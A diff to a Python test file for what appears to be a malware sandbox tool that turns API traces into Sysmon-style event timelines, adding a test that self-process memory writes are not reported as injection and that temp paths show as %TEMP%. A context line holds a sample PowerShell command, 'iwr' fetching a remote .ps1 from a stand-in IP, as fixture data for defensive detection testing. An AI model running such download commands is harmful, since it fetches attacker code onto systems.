@@ -77,3 +77,19 @@ def test_jsonl_carries_the_sample_and_script_text() -> None:
                                                  scripts={"1a2b3c4d_stage.ps1": "iwr http://198.51.100.23/a.ps1"}).splitlines()]
     assert all(r["Image"] == "factura.vbs" for r in out)
     assert next(r for r in out if r["EventID"] == 4104)["ScriptBlockText"] == "iwr http://198.51.100.23/a.ps1"
+
+
+def test_own_memory_is_not_injection_and_temp_shows_as_windows() -> None:
+    """VirtualAllocEx / WriteProcessMemory on the current process (-1) are not Sysmon 10; the sandbox's temp
+    folder is shown as %TEMP%\\ for the Windows-modelled tools."""
+    from docutracex.dynamic import trace
+    ev = [{"api": "kernel32.VirtualAllocEx", "args": ["0xffffffffffffffff", "0x0", "0x1000"], "cat": "memory"},
+          {"api": "kernel32.WriteProcessMemory", "args": ["self", "0x5ac4", "45 bytes"], "cat": "process"},
+          {"api": "kernel32.WriteProcessMemory", "args": ["0x1a4", "0x5ac4", "45 bytes"], "cat": "process"},
+          {"api": "java.io.FileOutputStream", "args": ["/tmp/dtx-xe9hz49w/factura_2026-0187.txt"], "cat": "file",
+           "op": "file_write", "path": "/tmp/dtx-xe9hz49w/factura_2026-0187.txt"}]
+    t = trace.build({"tool": "java", "report": ev}, Path("/nonexistent"))
+    tl = timeline.build(t, "factura.jar")
+    assert [e["Arguments"].split(",")[0] for e in tl if e["EventID"] == 10] == ["0x1a4"]
+    assert t["files"][0]["path"] == "%TEMP%\\factura_2026-0187.txt"
+    assert any(e["EventID"] == 11 and e["TargetFilename"] == "%TEMP%\\factura_2026-0187.txt" for e in tl)
